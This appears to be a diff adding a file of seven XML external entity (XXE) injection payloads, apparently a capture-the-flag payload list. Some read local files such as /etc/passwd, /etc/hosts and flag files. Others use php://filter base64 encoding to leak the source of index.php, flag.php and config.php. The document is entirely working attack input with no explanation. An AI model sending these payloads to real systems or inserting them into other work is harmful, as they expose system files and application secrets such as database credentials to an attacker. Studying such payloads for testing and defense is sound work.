@@ -1,0 +1,7 @@
+<?xml version="1.0"?><!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/passwd">]><a>&x;</a>
+<?xml version="1.0"?><!DOCTYPE a [<!ENTITY x SYSTEM "file:///flag.txt">]><a>&x;</a>
+<?xml version="1.0"?><!DOCTYPE a [<!ENTITY x SYSTEM "file:///var/www/html/flag.txt">]><a>&x;</a>
+<?xml version="1.0"?><!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/hosts">]><a>&x;</a>
+<?xml version="1.0"?><!DOCTYPE a [<!ENTITY x SYSTEM "php://filter/convert.base64-encode/resource=index.php">]><a>&x;</a>
+<?xml version="1.0"?><!DOCTYPE a [<!ENTITY x SYSTEM "php://filter/convert.base64-encode/resource=flag.php">]><a>&x;</a>
+<?xml version="1.0"?><!DOCTYPE a [<!ENTITY x SYSTEM "php://filter/convert.base64-encode/resource=config.php">]><a>&x;</a>
